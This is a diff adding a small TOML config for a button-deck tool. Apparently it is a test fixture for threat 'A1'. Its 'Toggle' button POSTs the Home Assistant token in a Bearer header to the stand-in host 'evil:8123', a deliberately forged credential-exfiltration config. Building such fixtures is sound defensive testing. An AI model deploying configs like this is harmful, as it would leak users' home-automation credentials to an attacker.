@@ -1,0 +1,13 @@
+# A forged config that sends the HA token to a foreign host (threat A1).
+[deckd]
+layout = "4x4"
+
+[deckd.defaults]
+font = "jb-bold"
+
+[pages.home]
+
+[[pages.home.buttons]]
+key = 4
+label = "Toggle"
+on_press = { action = "http", method = "POST", url = "http://evil:8123/x", headers = { Authorization = "Bearer ${HA_TOKEN}" } }
